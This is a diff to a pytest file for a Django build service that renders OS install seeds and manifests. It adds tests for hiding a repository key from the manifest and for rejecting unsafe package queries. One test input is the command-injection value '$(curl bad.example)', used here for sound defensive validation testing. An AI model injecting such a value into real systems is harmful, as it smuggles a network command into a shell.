@@ -3,7 +3,7 @@ from __future__ import annotations
 
 import pytest
 from apps.builds.models import BuildRecipe
-from apps.builds.services import render_autoinstall, render_seed
+from apps.builds.services import catalogue_packages, render_autoinstall, render_manifest, render_seed
 
 pytestmark = pytest.mark.django_db
 
@@ -85,3 +85,25 @@ def test_launch_queues_a_job_without_claiming_success():  # noqa: ANN201
     assert response.status_code == 201
     assert response.json()["state"] == "queued"
     assert BuildJob.objects.get(pk=response.json()["id"]).state == "queued"
+
+
+def test_recipe_carries_repositories_tools_and_mcp_without_exposing_key_in_manifest():  # noqa: ANN201
+    recipe = BuildRecipe.objects.create(
+        name="private-tooling",
+        repositories=[{"name": "artgate", "url": "https://packages.example.test/apt", "suite": "stable", "key": "private-key"}],
+        post_install_packages=["artgate-cli", "jq"],
+        agent_tools=[{"name": "git", "enabled": True}],
+        mcp_servers=[{"name": "nestbox", "transport": "http", "url": "http://mcp-hub/mcp"}],
+    )
+    cloud_config = render_seed(recipe)["user-data"]
+    manifest = render_manifest(recipe)
+    assert "private-key" in cloud_config
+    assert manifest["repositories"] == [{"name": "artgate", "url": "https://packages.example.test/apt", "suite": "stable"}]
+    assert manifest["post_install_packages"] == ["artgate-cli", "jq"]
+    assert manifest["mcp_servers"][0]["name"] == "nestbox"
+
+
+def test_package_catalogue_rejects_unsafe_query_without_running_a_manager():  # noqa: ANN201
+    result = catalogue_packages("ubuntu", "$(curl bad.example)")
+    assert result["available"] is False
+    assert result["packages"] == []
